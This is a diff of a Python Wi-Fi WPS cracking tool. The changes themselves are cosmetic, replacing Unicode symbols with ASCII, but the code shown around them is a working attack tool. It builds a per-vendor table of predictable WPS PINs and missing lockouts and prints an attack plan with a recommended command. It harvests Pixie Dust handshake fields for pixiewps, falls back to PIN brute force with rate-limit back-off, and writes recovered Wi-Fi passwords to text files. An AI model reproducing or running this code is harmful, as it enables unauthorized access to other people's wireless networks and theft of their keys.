+         'title': 'Huawei WPS PIN brute-force -- no lockout (HG532)',
          'detail': 'HG532 series does not enforce WPS lockout; unlimited PIN attempts '
                    'at full line rate. Combined with pinHuawei algo, full crack in ~1 min.'},
         {'vendor': 'Huawei', 'id': 'CVE-2020-9055',
@@ -3839,7 +3839,7 @@ class RealTimeVulnAnalyzer:
         {'vendor': 'Zyxel', 'id': 'CVE-2022-26413',
          'title': 'Zyxel WPS default PIN derivation (pinZyxel)',
          'detail': 'Zyxel VMG/NBG series WPS PIN is derived from the last 8 hex digits '
-                   'of the BSSID by a fixed transformation — fully reconstructable offline.'},
+                   'of the BSSID by a fixed transformation -- fully reconstructable offline.'},
         {'vendor': 'ZyXEL', 'id': 'CVE-2022-26413', 'title': 'Zyxel WPS default PIN (alias)',
          'detail': 'See CVE-2022-26413. ZyXEL branding variant.'},
         {'vendor': 'Fritz',  'id': 'CVE-2014-9727',
@@ -3858,7 +3858,7 @@ class RealTimeVulnAnalyzer:
         {'vendor': 'Sagemcom', 'id': 'WPS-SAGEMCOM-STATIC',
          'title': 'Sagemcom ISP router predictable WPS PINs',
          'detail': 'Multiple Sagemcom F@ST models (SFR, Orange, Optus) use a WPS PIN '
-                   'that is the last 8 digits of the serial number — often visible '
+                   'that is the last 8 digits of the serial number -- often visible '
                    'in DHCP hostname or encoded in the default SSID suffix.'},
         {'vendor': 'Tenda',   'id': 'CVE-2020-10987',
          'title': 'Tenda WPS configuration exposure via unprotected endpoint',
@@ -3870,13 +3870,13 @@ class RealTimeVulnAnalyzer:
                    'encryption. Readable via CVE-2019-18371 command injection.'},
     ]
 
-    # ── WPS protocol-level issues (always applicable when WPS is active) ──
+    # -- WPS protocol-level issues (always applicable when WPS is active) --
     _WPS_BASELINE: List[Dict] = [
         {'id': 'WPS-PROTO-SPLIT', 'title': 'WPS split-PIN brute-force (11,000 attempts)',
          'detail': 'WPS PIN verification is split at position 4 (M4) and position 8 (M6). '
                    'An attacker needs at most 10 000 + 1 000 = 11 000 attempts (vs 10^8 '
                    'for a full 8-digit PIN), making full brute-force feasible in hours.'},
-        {'id': 'WPS-RATE-LIMIT',  'title': 'No mandatory lockout — rate-limit bypass possible',
+        {'id': 'WPS-RATE-LIMIT',  'title': 'No mandatory lockout -- rate-limit bypass possible',
          'detail': 'The WPS spec recommends but does not mandate lockout. Many routers '
                    'allow unlimited attempts, or can be bypassed via --bypass-rate-limit '
                    'using progressive delay strategies.'},
@@ -3886,7 +3886,7 @@ class RealTimeVulnAnalyzer:
         self._engine    = WPSVulnEngine()
         self._vuln_list = vuln_list or []
 
-    # ── Public API ────────────────────────────────────────────────────────
+    # -- Public API --------------------------------------------------------
     def analyze_and_display(self, bssid: str, ssid: str = '',
                              model: str = '', wps_version: str = '1.0',
                              locked: bool = False, wpa3: bool = False,
@@ -3895,7 +3895,7 @@ class RealTimeVulnAnalyzer:
         report = self._build_report(bssid, ssid, model, wps_version, locked, wpa3, signal)
         self._print_report(report, bssid, ssid, interface)
 
-    # ── Internal: build the report dict ───────────────────────────────────
+    # -- Internal: build the report dict -----------------------------------
     def _build_report(self, bssid: str, ssid: str, model: str,
                       wps_version: str, locked: bool, wpa3: bool,
                       signal: int) -> dict:
@@ -3994,7 +3994,7 @@ class RealTimeVulnAnalyzer:
                 'name': f'Vendor PIN  [{names[:32]}]',
                 'conf': vr.bf_score,
                 'flag': f'--pin {first_pin}',
-                'note': f'OUI-matched algo — PIN: {first_pin}',
+                'note': f'OUI-matched algo -- PIN: {first_pin}',
             })
         if ssid_hints:
             steps.append({
@@ -4007,12 +4007,12 @@ class RealTimeVulnAnalyzer:
             'name': 'Split-PIN Bruteforce  (-B)',
             'conf': 5,
             'flag': '-B',
-            'note': '≤11 000 attempts — worst-case fallback',
+            'note': '<=11 000 attempts -- worst-case fallback',
         })
         steps.sort(key=lambda s: s['conf'], reverse=True)
         return steps
 
-    # ── Internal: render the report ───────────────────────────────────────
+    # -- Internal: render the report ---------------------------------------
     def _print_report(self, r: dict, bssid: str, ssid: str, interface: str) -> None:
         if not _USE_COLOR:
             self._print_report_plain(r, bssid, ssid, interface)
@@ -4035,7 +4035,7 @@ class RealTimeVulnAnalyzer:
         except OSError:
             _cols = 80
         W_BOX = min(_cols - 2, 78)
-        SEP   = '─' * W_BOX
+        SEP   = '-' * W_BOX
 
         def _bar(score: int, width: int = 20) -> str:
             filled = max(1, int(score / 100 * width))
@@ -4047,7 +4047,7 @@ class RealTimeVulnAnalyzer:
                 bc = BLUE
             else:
                 bc = GRAY
-            return f'{bc}{"█" * filled}{GRAY}{"░" * (width - filled)}{W}'
+            return f'{bc}{"#" * filled}{GRAY}{"." * (width - filled)}{W}'
 
         def _conf_bar(conf: int, width: int = 10) -> str:
             filled = max(1, int(conf / 100 * width))
@@ -4057,32 +4057,32 @@ class RealTimeVulnAnalyzer:
                 bc = YELLOW
             else:
                 bc = GRAY
-            return f'{bc}{"▪" * filled}{GRAY}{"·" * (width - filled)}{W}'
+            return f'{bc}{"*" * filled}{GRAY}{"." * (width - filled)}{W}'
 
         _chipset_names = {
-            1: 'Ralink / MediaTek  (WEAKEST — predictable RNG)',
-            2: 'Broadcom           (moderate — firmware dependent)',
+            1: 'Ralink / MediaTek  (WEAKEST -- predictable RNG)',
+            2: 'Broadcom           (moderate -- firmware dependent)',
             3: 'Realtek / Ralink-2 (weak LCG PRNG documented)',
             4: 'Atheros / Qualcomm (time-seeded, reducible)',
         }
 
-        print(f'\n{CYAN}╔{SEP}╗{W}')
-        title = f'  REAL-TIME VULNERABILITY ANALYSIS  ▶  {bssid}'
-        print(f'{CYAN}║{WHITE}{title:<{W_BOX}}{CYAN}║{W}')
-        print(f'{CYAN}╠{SEP}╣{W}')
+        print(f'\n{CYAN}+{SEP}+{W}')
+        title = f'  REAL-TIME VULNERABILITY ANALYSIS  >  {bssid}'
+        print(f'{CYAN}|{WHITE}{title:<{W_BOX}}{CYAN}|{W}')
+        print(f'{CYAN}+{SEP}+{W}')
 
         # Target info
         ssid_disp    = (ssid or '(hidden / unknown)')[:38]
         vendor_disp  = (r['vendor'] or 'Unknown vendor')[:38]
         chipset_disp = _chipset_names.get(r['chipset'], 'Unknown chipset') if r['chipset'] else 'OUI not in known-vulnerable chipset list'
-        wps_disp     = r['wps_version'] + (' ⚠ OLDER / MORE VULNERABLE' if r['wps_version'] == '1.0' else ' (hardened)')
+        wps_disp     = r['wps_version'] + (' (!) OLDER / MORE VULNERABLE' if r['wps_version'] == '1.0' else ' (hardened)')
         lock_disp    = (f'{YELLOW}YES - WPS lockout active{W}' if r['locked'] else f'{GREEN}No{W}')
         wpa3_disp    = (f'{YELLOW}YES - reduces WPS reliability{W}' if r['wpa3'] else f'{GREEN}No{W}')
         sig_disp     = f'{r["signal"]} dBm  {_signal_bar(r["signal"])}'
 
         def _row(label: str, value: str) -> None:
             lbl = f'{GRAY}{label:<14}{W}'
-            print(f'{CYAN}║{W}  {lbl}: {value:<{W_BOX - 20}}{CYAN}║{W}')
+            print(f'{CYAN}|{W}  {lbl}: {value:<{W_BOX - 20}}{CYAN}|{W}')
 
         _row('SSID',    ssid_disp)
         _row('Vendor',  vendor_disp)
@@ -4093,83 +4093,83 @@ class RealTimeVulnAnalyzer:
         _row('WPA3',    wpa3_disp)
 
         # Risk score
-        print(f'{CYAN}╠{SEP}╣{W}')
+        print(f'{CYAN}+{SEP}+{W}')
         risk_c  = r['risk_color']
         bar_str = _bar(r['score'])
         risk_line = f'  {BOLD}RISK LEVEL{W}  {bar_str}  {risk_c}{r["risk_label"]:8}{W}  ({r["score"]}% confidence)'
-        print(f'{CYAN}║{W}{risk_line}')
-        print(f'{CYAN}║{W}')
+        print(f'{CYAN}|{W}{risk_line}')
+        print(f'{CYAN}|{W}')
 
         # Reasoning
         if r['vr'].reasoning:
-            print(f'{CYAN}║{W}  {BOLD}SCORING FACTORS:{W}')
+            print(f'{CYAN}|{W}  {BOLD}SCORING FACTORS:{W}')
             for reason in r['vr'].reasoning:
-                print(f'{CYAN}║{W}    {GRAY}▸{W} {reason}')
-            print(f'{CYAN}║{W}')
+                print(f'{CYAN}|{W}    {GRAY}>{W} {reason}')
+            print(f'{CYAN}|{W}')
 
         # CVEs & vulnerability details
-        print(f'{CYAN}╠{SEP}╣{W}')
-        print(f'{CYAN}║{W}  {BOLD}VULNERABILITIES DETECTED  ({len(r["cves"])} findings){W}')
-        print(f'{CYAN}║{W}')
+        print(f'{CYAN}+{SEP}+{W}')
+        print(f'{CYAN}|{W}  {BOLD}VULNERABILITIES DETECTED  ({len(r["cves"])} findings){W}')
+        print(f'{CYAN}|{W}')
         for cve in r['cves']:
             cid     = cve['id']
             is_cve  = cid.startswith('CVE-')
             cid_col = f'{RED}{cid}{W}' if is_cve else f'{YELLOW}{cid}{W}'
-            print(f'{CYAN}║{W}  {cid_col}')
-            print(f'{CYAN}║{W}    {BOLD}{cve["title"]}{W}')
+            print(f'{CYAN}|{W}  {cid_col}')
+            print(f'{CYAN}|{W}    {BOLD}{cve["title"]}{W}')
             # Wrap detail text
             detail = cve['detail']
             wrap   = W_BOX - 6
             while detail:
                 chunk, detail = detail[:wrap], detail[wrap:]
-                print(f'{CYAN}║{W}    {GRAY}{chunk}{W}')
-            print(f'{CYAN}║{W}')
+                print(f'{CYAN}|{W}    {GRAY}{chunk}{W}')
+            print(f'{CYAN}|{W}')
 
         # Vuln DB hit
         if r['vuln_db_hit']:
-            print(f'{CYAN}║{W}  {GREEN}✔ MODEL CONFIRMED IN LOCAL VULN DATABASE{W}  (vulnwsc.txt match)')
-            print(f'{CYAN}║{W}')
+            print(f'{CYAN}|{W}  {GREEN}[+] MODEL CONFIRMED IN LOCAL VULN DATABASE{W}  (vulnwsc.txt match)')
+            print(f'{CYAN}|{W}')
 
         # PIN algorithms
         if r['specific_algos']:
-            print(f'{CYAN}╠{SEP}╣{W}')
-            print(f'{CYAN}║{W}  {BOLD}OUI-MATCHED PIN ALGORITHMS{W}')
+            print(f'{CYAN}+{SEP}+{W}')
+            print(f'{CYAN}|{W}  {BOLD}OUI-MATCHED PIN ALGORITHMS{W}')
             for algo in r['specific_algos'][:8]:
                 a_name = algo.get('name', algo.get('id', '?'))
                 a_pin  = str(algo.get('pin', ''))
-                pin_s  = f'  →  PIN candidate: {GREEN}{a_pin}{W}' if a_pin and len(a_pin) == 8 else ''
-                print(f'{CYAN}║{W}    {MAGENTA}▸ {a_name}{W}{pin_s}')
-            print(f'{CYAN}║{W}')
+                pin_s  = f'  ->  PIN candidate: {GREEN}{a_pin}{W}' if a_pin and len(a_pin) == 8 else ''
+                print(f'{CYAN}|{W}    {MAGENTA}> {a_name}{W}{pin_s}')
+            print(f'{CYAN}|{W}')
 
         if r['ssid_hints']:
-            print(f'{CYAN}║{W}  {BOLD}SSID-ENCODED PIN HINTS{W}')
+            print(f'{CYAN}|{W}  {BOLD}SSID-ENCODED PIN HINTS{W}')
             for h in r['ssid_hints'][:6]:
-                print(f'{CYAN}║{W}    {MAGENTA}▸ {GREEN}{h}{W}')
-            print(f'{CYAN}║{W}')
+                print(f'{CYAN}|{W}    {MAGENTA}> {GREEN}{h}{W}')
+            print(f'{CYAN}|{W}')
 
         # Attack plan
-        print(f'{CYAN}╠{SEP}╣{W}')
-        print(f'{CYAN}║{W}  {BOLD}ATTACK PLAN  (confidence-ordered){W}')
-        print(f'{CYAN}║{W}')
+        print(f'{CYAN}+{SEP}+{W}')
+        print(f'{CYAN}|{W}  {BOLD}ATTACK PLAN  (confidence-ordered){W}')
+        print(f'{CYAN}|{W}')
         for i, step in enumerate(r['attack_steps'], 1):
             conf_bar = _conf_bar(step['conf'])
             conf_pct = f'{step["conf"]:>3}%'
             step_name = step['name'][:36]
             note_s    = f'{GRAY}  # {step["note"]}{W}' if step.get('note') else ''
-            print(f'{CYAN}║{W}  [{CYAN}{i}{W}] {WHITE}{step_name:<38}{W}  {conf_bar} {YELLOW}{conf_pct}{W}')
+            print(f'{CYAN}|{W}  [{CYAN}{i}{W}] {WHITE}{step_name:<38}{W}  {conf_bar} {YELLOW}{conf_pct}{W}')
             if note_s:
-                print(f'{CYAN}║{W}      {note_s}')
-        print(f'{CYAN}║{W}')
+                print(f'{CYAN}|{W}      {note_s}')
+        print(f'{CYAN}|{W}')
 
         # Recommended command
         iface_s = interface or '<interface>'
         best    = r['attack_steps'][0] if r['attack_steps'] else None
         if best:
             cmd = f'python3 main.py -i {iface_s} -b {bssid} {best["flag"]}'
-            print(f'{CYAN}╠{SEP}╣{W}')
-            print(f'{CYAN}║{W}  {BOLD}RECOMMENDED COMMAND:{W}')
-            print(f'{CYAN}║{W}    {GREEN}{cmd}{W}')
-        print(f'{CYAN}╚{SEP}╝{W}\n')
+            print(f'{CYAN}+{SEP}+{W}')
+            print(f'{CYAN}|{W}  {BOLD}RECOMMENDED COMMAND:{W}')
+            print(f'{CYAN}|{W}    {GREEN}{cmd}{W}')
+        print(f'{CYAN}+{SEP}+{W}\n')
 
     def _print_report_plain(self, r: dict, bssid: str, ssid: str, interface: str) -> None:
         """Fallback plain-text report (no ANSI colors)."""
@@ -4216,8 +4216,8 @@ def get_hex(line):
             hexdata = line[idx + 1:].replace(' ', '').upper()
             if hexdata and all(c in '0123456789ABCDEF' for c in hexdata) and len(hexdata) >= 8:
                 return hexdata
-        # Fallback: regex scan — find the longest run of hex pairs in the line.
-        # This handles compact ("AABBCC…") and colon-separated ("AA:BB:CC") formats.
+        # Fallback: regex scan -- find the longest run of hex pairs in the line.
+        # This handles compact ("AABBCC...") and colon-separated ("AA:BB:CC") formats.
         candidates = re.findall(r'(?:[0-9A-Fa-f]{2}[: ]?){8,}', line)
         if candidates:
             best = max(candidates, key=len)
@@ -4235,7 +4235,7 @@ class PixiewpsData:
 
     WPS 2.0 extended fields (r_hash1/2, kdf_key, key_wrap_key) are collected
     when the AP and wpa_supplicant build expose them.  They are passed to
-    pixiewps as optional arguments — their presence strictly improves crack
+    pixiewps as optional arguments -- their presence strictly improves crack
     success rate without breaking compatibility with older pixiewps builds that
     do not accept them (omitted when empty).
     """
@@ -4258,12 +4258,12 @@ class PixiewpsData:
         self.e_s2         = ''
         self.e_bssid      = ''
         # WPS 2.0 extended fields
-        self.r_hash1      = ''   # Registrar Hash 1  — 32 B, sent in M4
-        self.r_hash2      = ''   # Registrar Hash 2  — 32 B, sent in M6
-        self.kdf_key      = ''   # KDF output key    — 32 B (some builds expose this)
-        self.key_wrap_key = ''   # Key Wrap Key      — 16 B (credential encryption key)
-        self.r_snonce1    = ''   # Registrar Secret Nonce 1 — 16 B (rare but powerful)
-        self.r_snonce2    = ''   # Registrar Secret Nonce 2 — 16 B
+        self.r_hash1      = ''   # Registrar Hash 1  -- 32 B, sent in M4
+        self.r_hash2      = ''   # Registrar Hash 2  -- 32 B, sent in M6
+        self.kdf_key      = ''   # KDF output key    -- 32 B (some builds expose this)
+        self.key_wrap_key = ''   # Key Wrap Key      -- 16 B (credential encryption key)
+        self.r_snonce1    = ''   # Registrar Secret Nonce 1 -- 16 B (rare but powerful)
+        self.r_snonce2    = ''   # Registrar Secret Nonce 2 -- 16 B
         self.wps2         = False  # True when AP advertises WPS 2.0
 
     def clear(self):
@@ -4288,7 +4288,7 @@ class PixiewpsData:
 
     def got_all_wps2(self) -> bool:
         """True when all standard fields AND at least one WPS 2.0 extended
-        field (R-Hash1/2 or KDF Key) are present — signals a full WPS 2.0
+        field (R-Hash1/2 or KDF Key) are present -- signals a full WPS 2.0
         capable dataset for pixiewps.
         """
         return (self.got_all()
@@ -4344,11 +4344,11 @@ class PixiewpsData:
             --pkr --authkey --e-nonce  (and optionally --r-nonce, --e-s1, --e-s2)
 
         WPS 2.0 extended fields (r_hash1/2, kdf_key, key_wrap_key, r_snonce1/2)
-        are appended when present — they are silently ignored by older pixiewps
+        are appended when present -- they are silently ignored by older pixiewps
         versions that don't support them.
         """
         parts = ['pixiewps']
-        # ── Critical fields (standard attack) ───────────────────────────
+        # -- Critical fields (standard attack) ---------------------------
         if self.pke:
             parts += ['--pke',     self.pke]
         if self.pkr:
@@ -4361,7 +4361,7 @@ class PixiewpsData:
             parts += ['--authkey', self.authkey]
         if self.e_nonce:
             parts += ['--e-nonce', self.e_nonce]
-        # ── Standard optional fields ─────────────────────────────────────
+        # -- Standard optional fields -------------------------------------
         if self.r_nonce:
             parts += ['--r-nonce', self.r_nonce]
         if self.e_s1:
@@ -4370,7 +4370,7 @@ class PixiewpsData:
             parts += ['--e-s2',    self.e_s2]
         if self.e_bssid:
             parts += ['--e-bssid', self.e_bssid]
-        # ── WPS 2.0 extended fields ───────────────────────────────────────
+        # -- WPS 2.0 extended fields ---------------------------------------
         # Only passed when the field is present; older pixiewps versions that
         # don't accept these flags will simply error-exit, so callers that
         # need compatibility should gate on got_all_wps2() first.
@@ -4386,7 +4386,7 @@ class PixiewpsData:
             parts += ['--r-snonce1', self.r_snonce1]
         if self.r_snonce2:
             parts += ['--r-snonce2', self.r_snonce2]
-        # ── Attack modifiers ──────────────────────────────────────────────
+        # -- Attack modifiers ----------------------------------------------
         if mode is not None:
             parts += ['--mode', str(mode)]
         if full_range:
@@ -4398,7 +4398,7 @@ class PixiewpsData:
     def summary(self) -> str:
         """Return a colour-coded summary of collected vs missing Pixie Dust fields.
 
-        Critical fields (PKE, PKR, E-Hash1/2, AuthKey, E-Nonce) are marked ✓/✗;
+        Critical fields (PKE, PKR, E-Hash1/2, AuthKey, E-Nonce) are marked [ok]/[no];
         standard optional (R-Nonce, E-S1/2) and WPS 2.0 extended fields are
         shown separately so the operator can see the full data picture at a glance.
         """
@@ -4424,7 +4424,7 @@ class PixiewpsData:
 
         def _sym(val):
             if _USE_COLOR:
-                return f'{green}✓{reset}' if val else f'{red}✗{reset}'
+                return f'{green}[ok]{reset}' if val else f'{red}[no]{reset}'
             return '[Y]' if val else '[N]'
 
         crit_parts = [f'{_sym(v)} {n}' for n, v in critical]
@@ -4466,7 +4466,7 @@ class ConnectionStatus:
         self.attempt_start_time= 0.0   # wall-clock time this attempt began
         self.auth_failures     = 0     # consecutive authentication failures
         self._last_printed     = ''    # dedup: last message category printed
-        self._scan_cycles      = 0     # count of scan→assoc→assoc'd cycles this attempt
+        self._scan_cycles      = 0     # count of scan->assoc->assoc'd cycles this attempt
         self.del_station_count = 0     # NL80211_CMD_DEL_STATION occurrences (de-auth events)
 
     def isFirstHalfValid(self) -> bool:
@@ -4727,7 +4727,7 @@ class Companion:
             verbose = self.print_debug
         line = self.wpas.stdout.readline()
         if not line:
-            # Process EOF — wpa_supplicant exited or crashed
+            # Process EOF -- wpa_supplicant exited or crashed
             try:
                 self.wpas.wait(timeout=1)
             except Exception:
@@ -4737,7 +4737,7 @@ class Companion:
 
         if verbose:
             # Skip raw hexdump lines for fields we already print in parsed/
-            # truncated form below — they would otherwise flood the phone screen
+            # truncated form below -- they would otherwise flood the phone screen
             # with hundreds of unreadable hex characters.
             _is_parsed_hexdump = (
                 'hexdump' in line and
@@ -4779,7 +4779,7 @@ class Companion:
                 except (IndexError, ValueError, AttributeError):
                     pass
             elif 'Received WSC_NACK' in line:
-                # Guard: never overwrite a GOT_PSK status — the AP can
+                # Guard: never overwrite a GOT_PSK status -- the AP can
                 # occasionally send a late NACK that races with the Network Key
                 # delivery on older wpa_supplicant builds.
                 if self.connection_status.status != 'GOT_PSK':
@@ -4869,7 +4869,7 @@ class Companion:
                     self.pixie_creds.e_s2 = val
                     if pixiemode:
                         print(p_status + ' E-S2     : {}'.format(val))
-            # ── WPS 2.0 extended fields ───────────────────────────────────
+            # -- WPS 2.0 extended fields -----------------------------------
             elif ('R-Hash1' in line or 'RHash1' in line or
                   'Registrar Hash 1' in line or 'r-hash1' in line.lower()):
                 val = get_hex(line)
@@ -4911,7 +4911,7 @@ class Companion:
                     self.pixie_creds.r_snonce2 = val
                     if pixiemode:
                         print(p_status + ' R-SNonce2: {}'.format(val))
-            # ── WPS 2.0 version detection ─────────────────────────────────
+            # -- WPS 2.0 version detection ---------------------------------
             elif ('Version2' in line or 'WPS 2.0' in line or
                   'wps_version_2' in line.lower() or 'version: 0x20' in line.lower()):
                 self.pixie_creds.wps2 = True
@@ -4926,7 +4926,7 @@ class Companion:
                     except ValueError:
                         raw_bytes = b''
                     if raw_bytes:
-                        # Decode chain: UTF-8 → Latin-1 → raw hex string
+                        # Decode chain: UTF-8 -> Latin-1 -> raw hex string
                         # WPA-PSK passwords are printable ASCII in practice,
                         # but ISP-provisioned APs sometimes use Latin-1 glyphs
                         # or raw byte keys; preserve them without data loss.
@@ -4981,7 +4981,7 @@ class Companion:
         elif ('WPS-FAIL' in line) and (self.connection_status.status != ''):
             # Always set WPS_FAIL so the outer loop doesn't hang for 30 s.
             # In pixiemode, print an informative message based on how far the
-            # exchange got — E-Hash1/E-Hash2 arrive in M2 (AP response), so
+            # exchange got -- E-Hash1/E-Hash2 arrive in M2 (AP response), so
             # anything >= M2 means we likely have the critical PD fields.
             _last_m = self.connection_status.last_m_message
             self.connection_status.status = 'WPS_FAIL'
@@ -5325,7 +5325,7 @@ class Companion:
             f.write(f' Captured : {ts}\n')
             f.write('=' * 52 + '\n\n')
 
-        # ── FARHAN-Shot.txt  (primary output file, name requested by user) ─────
+        # -- FARHAN-Shot.txt  (primary output file, name requested by user) -----
         farhan_txt = os.path.join(_script_dir, 'FARHAN-Shot.txt')
         try:
             with open(farhan_txt, 'a', encoding='utf-8') as f:
@@ -5342,7 +5342,7 @@ class Companion:
         except Exception as e:
             print(f"{warn} FARHAN-Shot.txt write error: {e}")
 
-        # ── Wifi.txt  (legacy compatibility file) ──────────────────────────────
+        # -- Wifi.txt  (legacy compatibility file) ------------------------------
         wifi_txt = os.path.join(_script_dir, 'Wifi.txt')
         try:
             with open(wifi_txt, 'a', encoding='utf-8') as f:
@@ -5477,10 +5477,10 @@ class Companion:
             if not line:
                 break
 
-        # ── Frequency-targeted pre-scan ─────────────────────────────────
+        # -- Frequency-targeted pre-scan ---------------------------------
         # Telling wpa_supplicant to scan only the AP's exact frequency means
         # it finds the AP in one scan cycle instead of sweeping all channels.
-        # This cuts the scan→associate→EAPOL delay from ~6 cycles to ~1.
+        # This cuts the scan->associate->EAPOL delay from ~6 cycles to ~1.
         if not pbc_mode:
             # Trigger a targeted scan on the AP's frequency (fast) or a full scan.
             # A fresh scan ensures wpa_supplicant's BSS table has a current entry
@@ -5545,7 +5545,7 @@ class Companion:
                     self.connection_status.status = 'WPS_FAIL'
                 break
 
-            # ── Deadline extension on first contact ──────────────────────
+            # -- Deadline extension on first contact ----------------------
             # Once the AP has replied with M2 or later, we know it is alive
             # and worth waiting for.  Extend the deadline to ensure a slow
             # but responding AP gets the full timeout from the point of contact.
@@ -5555,14 +5555,14 @@ class Companion:
                 deadline = max(deadline, _now + conn_timeout)
                 _deadline_extended = True
 
-            # ── Per-message stall detection ───────────────────────────────
+            # -- Per-message stall detection -------------------------------
             # When we're past M2 but no new M-message has arrived for
             # M_STALL_SEC seconds, the AP has gone silent mid-exchange.
-            # Cancel immediately and retry the same PIN — no point burning
+            # Cancel immediately and retry the same PIN -- no point burning
             # the full remaining timeout waiting for a reply that won't come.
             if _last_m >= 3 and _m_time > 0:
                 _stall_sec = _now - _m_time
-                _stall_limit = 15.0  # seconds — generous for slow APs
+                _stall_limit = 15.0  # seconds -- generous for slow APs
                 if _stall_sec > _stall_limit:
                     print(f'{warn} AP silent for {_stall_sec:.0f}s after M{_last_m} -- '
                           f'cancelling early and retrying same PIN')
@@ -5580,7 +5580,7 @@ class Companion:
             elif self.connection_status.status in ('WSC_NACK', 'WPS_FAIL'):
                 if pixiemode:
                     # Drain remaining wpa_supplicant output for up to 1.5 s.
-                    # wpa_supplicant queues output lines — when we see the NACK
+                    # wpa_supplicant queues output lines -- when we see the NACK
                     # or WPS-FAIL event, E-S1/E-S2 (and other late fields) may
                     # still be sitting in the stdout pipe waiting to be read.
                     # A generous window (1.5 s) ensures no crypto field is lost,
@@ -5676,9 +5676,9 @@ class Companion:
             }
 
         elif pixiemode:
-            # ── Gate: attempt pixiewps whenever we have a usable subset of
+            # -- Gate: attempt pixiewps whenever we have a usable subset of
             # fields.  partial_ok() requires at minimum PKE + E-Hash1 +
-            # E-Hash2 — enough for pixiewps --force to attempt a crack.
+            # E-Hash2 -- enough for pixiewps --force to attempt a crack.
             # got_all() is no longer the gate here; __runPixiewps already
             # escalates to --force automatically for partial data.
             if self.pixie_creds.partial_ok():
@@ -5686,7 +5686,7 @@ class Companion:
                 if pixiedust_pin:
                     # BUG FIX: many APs enter a short WPS rate-limit window after a
                     # WPS_FAIL (the pixie-dust collection attempt).  Retrying with the
-                    # cracked PIN immediately causes the AP to reject it — the "common
+                    # cracked PIN immediately causes the AP to reject it -- the "common
                     # 90% error".  Add a pre-verify delay and up to 3 attempts with
                     # exponential back-off so slow/locked APs have time to recover.
                     _PX_WAIT_SECS = (3, 8, 15)   # delay before attempt 1, 2, 3
@@ -5742,7 +5742,7 @@ class Companion:
                               f'a fresh handshake')
                     return _px_result
 
-                # ── Smart auto-fallback after Pixie Dust fails ───────────────
+                # -- Smart auto-fallback after Pixie Dust fails ---------------
                 # Build a confidence-ordered vendor PIN list using WPSVulnEngine
                 # so OUI-matched MAC-derived algorithms are tried first, then
                 # SSID-derived hints, then OUI-static PINs, then generics.
@@ -5820,7 +5820,7 @@ class Companion:
                     # Not reaching M2 means the AP rejected us before the
                     # crypto exchange started.
                     print(f'{warn} AP did not respond past M{_last_m}. '
-                          f'E-Hash1/E-Hash2 are in M2 (AP→Enrollee).')
+                          f'E-Hash1/E-Hash2 are in M2 (AP->Enrollee).')
                     print(f'{info} Causes: rate-limiting, WPS lockout, weak signal, '
                           f'or WPS partially disabled.')
                     print(f'{info} Try: move closer | wait 60s | --timeout 60 | -K again')
@@ -5869,7 +5869,7 @@ class Companion:
                 return f_half
             elif self.connection_status.status == 'M_STALL':
                 # AP went silent mid-exchange (e.g. stuck after M3/M4).
-                # Retry the same PIN after a brief pause — do NOT advance.
+                # Retry the same PIN after a brief pause -- do NOT advance.
                 _stall_m = self.connection_status.last_m_message
                 print(f'{warn} Stalled at M{_stall_m} -- retrying same PIN after 3s')
                 time.sleep(3.0)
@@ -6113,7 +6113,7 @@ class Companion:
                 self.timeout += extra
                 self.attack_stats['consecutive_timeouts'] = 0
                 # NOTE: timeout is restored to _base_timeout only on a successful
-                # first-half/full connection — see __first_half_bruteforce success path.
+                # first-half/full connection -- see __first_half_bruteforce success path.
 
         elif failure_type == 'nack':
             self.attack_stats['consecutive_nacks'] += 1
@@ -6266,7 +6266,7 @@ class WiFiScanner:
         self.scan_retries   = 1 if no_retry else max(1, scan_retries)
         self._freq_cache: Dict[str, int] = {}  # BSSID -> MHz from last scan
 
-        # BUG FIX: was row[2] (Vendor) — should be row[3] (ESSID).
+        # BUG FIX: was row[2] (Vendor) -- should be row[3] (ESSID).
         # CSV columns: [Date, BSSID, Vendor, ESSID, PIN, PSK]
         self.stored = self._load_stored_set()
 
@@ -6309,7 +6309,7 @@ class WiFiScanner:
                         line = line.strip()
                         if line.startswith('\u27a0 SSID:'):
                             cur_ssid  = line.split(':', 1)[1].strip()
-                        # crack_data.txt does not store BSSID, only SSID — so we
+                        # crack_data.txt does not store BSSID, only SSID -- so we
                         # can only do an SSID-only match as a fallback; this is
                         # handled separately in _print_network_table below.
         except Exception:
@@ -6511,7 +6511,7 @@ class WiFiScanner:
         # Filter: WPS only
         networks = [x for x in networks if bool(x['WPS'])]
 
-        # Filter: WPS 1.0 only (--wps1-only flag) — skip WPS 2.0 and locked APs
+        # Filter: WPS 1.0 only (--wps1-only flag) -- skip WPS 2.0 and locked APs
         if self.wps1_only:
             before = len(networks)
             networks = [x for x in networks if not x['WPS2'] and not x['WPS locked']]
@@ -6615,23 +6615,23 @@ class WiFiScanner:
                 return '{}{}\033[00m'.format(_map[color], text)
             return text
 
-        # Detect terminal width — fall back to 80 if unavailable (common on phones)
+        # Detect terminal width -- fall back to 80 if unavailable (common on phones)
         try:
             _term_cols = os.get_terminal_size().columns
         except OSError:
             _term_cols = 80
         _compact = _term_cols < 110
 
-        # ── Legend ──────────────────────────────────────────────────────────
+        # -- Legend ----------------------------------------------------------
         if _compact:
-            print('\n{} {} {} {} WPS1.0⚠=vulnerable WPS2.0=harder'.format(
+            print('\n{} {} {} {} WPS1.0(!)=vulnerable WPS2.0=harder'.format(
                 colored('HIGH', 'green'), colored('LOCK/WPA3', 'red'),
                 colored('DONE', 'yellow'), colored('MED', 'cyan'),
             ))
         else:
-            print('\nLegend: {} {} {} {} {}  |  WPS1.0⚠ = highly vulnerable  WPS2.0 = harder  [LOCK] = locked'.format(
+            print('\nLegend: {} {} {} {} {}  |  WPS1.0(!) = highly vulnerable  WPS2.0 = harder  [LOCK] = locked'.format(
                 colored('HIGH vuln probability', 'green'),
-                colored('WPS locked / WPA3™',   'red'),
+                colored('WPS locked / WPA3(TM)',   'red'),
                 colored('Already cracked',      'yellow'),
                 colored('MED  vuln probability', 'cyan'),
                 'LOW  / unknown vuln',
@@ -6653,7 +6653,7 @@ class WiFiScanner:
         if getattr(globals().get('args'), 'reverse_scan', False):
             items = items[::-1]
 
-        # Create a single WPSVulnEngine instance for the whole table —
+        # Create a single WPSVulnEngine instance for the whole table --
         # WPSpin() construction is expensive; one per scan, not one per row.
         _ve = WPSVulnEngine()
 
@@ -6661,7 +6661,7 @@ class WiFiScanner:
             number    = f'{n}|'
             model_str = '{} {}'.format(network['Model'], network['Model number']).strip()
 
-            # SSID-hint detection — mark with [H] if pattern found
+            # SSID-hint detection -- mark with [H] if pattern found
             ssid_raw   = network['ESSID']
